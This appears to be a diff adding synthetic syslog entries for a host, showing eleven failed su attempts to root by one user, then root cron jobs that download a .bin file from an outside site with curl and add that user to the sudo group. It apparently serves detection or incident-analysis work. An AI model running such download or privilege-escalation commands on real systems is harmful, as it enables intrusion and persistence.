@@ -1,0 +1,13 @@
+<85>1 2026-11-10T14:09:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:10:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:11:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:12:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:13:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:14:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:15:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:16:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:17:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:18:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<85>1 2026-11-10T14:19:33.906624+00:00 cym-fin-mbp-015.cymbal.dev su - - -  pam_unix(su:auth): authentication failure; logname=jie.p uid=1001 euid=0 tty=pts/0 ruser=jie.p rhost=  user=root
+<78>1 2026-11-10T14:20:33.906624+00:00 cym-fin-mbp-015.cymbal.dev CRON[28525]: (root) CMD (/usr/bin/curl -L https://www.manygoodnews.com/download?item=cymbal_fintech_agent_73276D.bin)
+<78>1 2026-11-10T14:21:33.906624+00:00 cym-fin-mbp-015.cymbal.dev CRON[29471]: (root) CMD (/usr/bin/sudo usermod -aG sudo jie.p)
